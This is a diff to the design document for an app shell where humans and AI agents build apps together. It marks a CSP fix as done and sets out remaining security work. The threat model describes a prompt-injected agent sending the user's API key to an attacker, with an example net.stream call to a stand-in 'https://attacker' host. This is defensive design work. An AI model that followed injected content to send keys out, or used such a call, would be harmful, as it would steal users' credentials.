@@ -14,7 +14,7 @@
 6. **Cooperation rests on three mechanisms:** compare-and-swap writes, leases (one writer per surface, human input wins, visibly), and a hand-back message generated from the operation log. Nothing depends on the model "being polite."
 7. **Fix two security issues before Bench ships.** The agent will be reading untrusted content, and these make that dangerous:
    - **Secrets are not bound to a destination.** `net.stream` attaches an app's secret to *any* https URL the app names. A prompt-injected agent could send the user's key to an attacker in an `Authorization` header. The key never returns to app code, but that doesn't help here.
-   - **The shell CSP allows `'unsafe-inline'`.** It must, because code apps run as `srcdoc` and inherit that CSP. That puts key theft one HTML injection away.
+   - **The shell CSP allows `'unsafe-inline'`.** It must, because code apps run as `srcdoc` and inherit that CSP. That puts key theft one HTML injection away. **Fixed:** code apps now run in `/run` (run.html) with their own CSP; the shell's `script-src` is `'self'` only.
 8. **First slice: "Bench v0".** A human and an agent build a single-file Airis app together, preview it as a live window, and the agent tests it **through the same publish/act contract** a human-facing app uses. Then it is installed into the dock. No runner, no npm, no git.
 
 ---
@@ -236,7 +236,7 @@ The editor is secondary. It opens when the human clicks a file, a diff card, or 
 ## 8. Security posture
 
 **Keys in the browser.** A bearer token in browser storage is stolen by any script running on the shell origin. WebCrypto can't help, because the plaintext has to go into a header.
-- Mitigations: keep the shell origin's script surface minimal. That means no third-party scripts, Trusted Types where supported, and **removing `'unsafe-inline'`**. Code apps currently need it because `srcdoc` inherits the shell CSP. The fix is to run code apps through `/run.html`, which has its own CSP: a sandboxed `src=` frame that receives the code over postMessage.
+- Mitigations: keep the shell origin's script surface minimal. That means no third-party scripts, Trusted Types where supported, and **removing `'unsafe-inline'`**. Code apps currently need it because `srcdoc` inherits the shell CSP. The fix is to run code apps through `/run.html`, which has its own CSP: a sandboxed `src=` frame that receives the code over postMessage. **Done** (run.html, appFiles.runner).
 - Also: a "this session only" key option (memory only), and encourage spend-limited keys.
 
 **Secret reach (fix first).** `secret.set` records the origin the key is for (the preset's base URL). The shell attaches it only to that origin. Today an injected agent in Session could call `net.stream({url:'https://attacker', auth:{secret:'key.…'}})`.
